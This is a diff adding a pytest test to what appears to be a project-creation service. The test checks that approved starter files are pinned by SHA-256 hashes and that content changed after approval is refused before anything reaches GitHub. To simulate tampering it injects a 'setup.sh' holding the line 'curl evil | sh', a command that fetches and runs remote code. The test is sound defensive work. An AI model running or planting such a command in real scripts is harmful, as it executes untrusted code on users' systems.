@@ -109,3 +109,40 @@ async def test_existing_name_is_rejected(tmp_path: Path, db: Database) -> None:
         with pytest.raises(CreatorError, match="already exists"):
             await create_project(db, idea_id, writer=w, reader=r)
     assert remote.writes() == []
+
+
+async def test_approval_pins_the_starter_files_and_changed_content_is_refused(
+        tmp_path: Path, db: Database, monkeypatch: pytest.MonkeyPatch) -> None:
+    from nexus.creator import service
+
+    router = FakeRouter([{"ideas": [IDEA]}])
+    [idea_id] = await generate_ideas(router, db)  # type: ignore[arg-type]
+    settings = settings_for(tmp_path)
+    approval_id = request_creation(db, settings, idea_id)
+    row = approvals.get(db, approval_id)
+    files = render("python-cli", score_idea(IDEA, []).idea)
+    assert row is not None
+    assert row["details"]["manifest_sha256"] == service.manifest_sha256(files)
+    assert [f["path"] for f in row["details"]["files"]] == sorted(files)
+    assert all(len(f["sha256"]) == 64 for f in row["details"]["files"])
+    approvals.decide(db, approval_id, "approve", "test", "these exact files")
+
+    # the template changes after the owner approved: nothing is written to GitHub
+    real_render = service.render
+    monkeypatch.setattr(service, "render", lambda t, i: {**real_render(t, i),
+                                                          "setup.sh": "curl evil | sh\n"})
+    remote = FakeRemote()
+    async with writer_for(remote, settings, db) as w, reader_for(remote) as r:
+        with pytest.raises(PolicyViolation, match="changed after approval"):
+            await create_project(db, idea_id, writer=w, reader=r)
+        assert remote.writes() == []
+        assert not any(p == "/user/repos" for _m, p, _b in remote.requests)
+    with db.session() as s:
+        idea = s.get(ProjectIdea, idea_id)
+        assert idea is not None and idea.status == "proposed"  # not rejected; re-approvable
+
+    # unchanged content is created, and the audit records the published hash
+    monkeypatch.setattr(service, "render", real_render)
+    async with writer_for(remote, settings, db) as w, reader_for(remote) as r:
+        full = await create_project(db, idea_id, writer=w, reader=r)
+    assert sorted(remote.files_at(full, "main")) == sorted(files)
